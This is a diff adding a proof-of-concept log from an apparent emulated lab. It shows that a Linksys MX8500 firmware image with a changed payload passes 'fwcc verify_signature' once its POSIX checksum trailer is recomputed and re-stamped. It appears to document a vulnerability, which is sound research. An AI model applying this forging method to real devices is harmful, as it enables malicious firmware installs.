@@ -1,0 +1,32 @@
+$ qemu-system-arm -M virt,highmem=off -cpu cortex-a15 -accel tcg -m 900 -smp 4 -kernel vmlinuz-6.1.0-50-armmp
+    -initrd <vendor UBIFS rootfs as initramfs + /lab/poc> -append 'rdinit=/lab/init ...'
+    -netdev user,restrict=on,...,hostfwd=tcp:127.0.0.1:59905-192.168.1.1:80   (serial console log)
+[POC] 2026-12-29 12:36:26  QEMU pid 557666, /lab/init at +16.0s, GET / 200 at +162.5s
++++POC 0 env+++
+[POC] /etc/product=diablo /etc/version=1.0.11.208937
+[POC] which gpg fwkey: 
+[POC] md5sum(vendor image)=87f7af961de3e5c1718fc2b3937dfe29
++++POC 1 wait for firmware services (syseventd / system-status / jnap-status)+++
+[POC] system-status=started jnap-status=ready uptime=182.24
++++POC 2 forge image (busybox cp/dd only)+++
+[POC] vendor image: 64356352 bytes, CRC-covered body 64356096 bytes
+[POC] vendor trailer[0:64]: .LINKSYS.01000407MX8500         42B690EC0       K0000000F03D76B0
+[POC] /etc/version inside image @0xa44178: vendor '1.0.11.208937' -> forged '1.0.11.208938'
++++POC A1 fwcc: payload changed, vendor checksum kept (negative control)+++
+[POC] $ fwcc verify_signature /tmp/FW_forged.img
+[fw.sh] verify_linksys_header
+[fw.sh] Checksum Error
+[POC] fwcc exit code = 2
++++POC A2 attacker recomputes POSIX cksum and re-stamps the .LINKSYS. trailer+++
+[POC] cksum over first 64356096 bytes = 2002787168 -> 77601B60
+[POC] forged trailer[0:64]: .LINKSYS.01000407MX8500         77601B600       K0000000F03D76B0
+[POC] md5sum(forged image)=6872e6619a94fdf655285402d47843e5
++++POC A3 fwcc: forged image with re-stamped checksum+++
+[POC] $ fwcc verify_signature /tmp/FW_forged.img
+[fw.sh] verify_linksys_header
+[fw.sh] verify_linksys_header: success
+[POC] fwcc exit code = 0
++++POC A4 fwcc: unmodified vendor image (reference)+++
+[fw.sh] verify_linksys_header
+[fw.sh] verify_linksys_header: success
+[POC] fwcc exit code = 0
